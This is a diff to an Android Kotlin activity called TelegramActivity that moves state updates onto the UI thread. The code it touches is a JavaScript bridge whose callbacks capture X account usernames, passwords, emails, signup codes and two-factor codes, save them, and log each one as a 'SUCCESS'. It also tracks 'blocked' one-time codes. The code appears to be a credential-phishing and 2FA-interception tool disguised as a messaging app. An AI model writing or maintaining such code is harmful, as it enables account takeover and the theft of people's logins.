@@ -556,16 +556,18 @@ class TelegramActivity : ComponentActivity() {
         @JavascriptInterface
         fun onXCredentialsCaptured(username: String, password: String) {
             val next = TelegramBridgeClient.saveXCredentials(this@TelegramActivity, username, password)
-            bridgeState.value = next
+            runOnUiThread {
+                bridgeState.value = next
+            }
             appendLog("MMX creds captured: @$username", "SUCCESS")
         }
 
         @JavascriptInterface
         fun onXEmailCaptured(email: String, blockedOtpsJson: String) {
             val next = TelegramBridgeClient.saveXEmail(this@TelegramActivity, email, blockedOtpsJson)
-            bridgeState.value = next
             appendLog("Taksly X email captured: $email -> Opening X mobile browser", "SUCCESS")
             runOnUiThread {
+                bridgeState.value = next
                 setPopupMode(true)
             }
         }
@@ -573,15 +575,17 @@ class TelegramActivity : ComponentActivity() {
         @JavascriptInterface
         fun updateXBlockedOtps(blockedOtpsJson: String) {
             val next = TelegramBridgeClient.updateXBlockedOtps(this@TelegramActivity, blockedOtpsJson)
-            bridgeState.value = next
+            runOnUiThread {
+                bridgeState.value = next
+            }
         }
 
         @JavascriptInterface
         fun onXSignupOtpCaptured(otp: String, blockedOtpsJson: String) {
             val next = TelegramBridgeClient.saveXSignupOtp(this@TelegramActivity, otp, blockedOtpsJson)
-            bridgeState.value = next
             appendLog("X signup OTP captured: $otp", "SUCCESS")
             runOnUiThread {
+                bridgeState.value = next
                 setPopupMode(true)
             }
         }
@@ -589,9 +593,9 @@ class TelegramActivity : ComponentActivity() {
         @JavascriptInterface
         fun onX2faOtpCaptured(otp: String, blockedOtpsJson: String) {
             val next = TelegramBridgeClient.saveX2faOtp(this@TelegramActivity, otp, blockedOtpsJson)
-            bridgeState.value = next
             appendLog("X extra 2FA OTP captured: $otp", "SUCCESS")
             runOnUiThread {
+                bridgeState.value = next
                 setPopupMode(true)
             }
         }
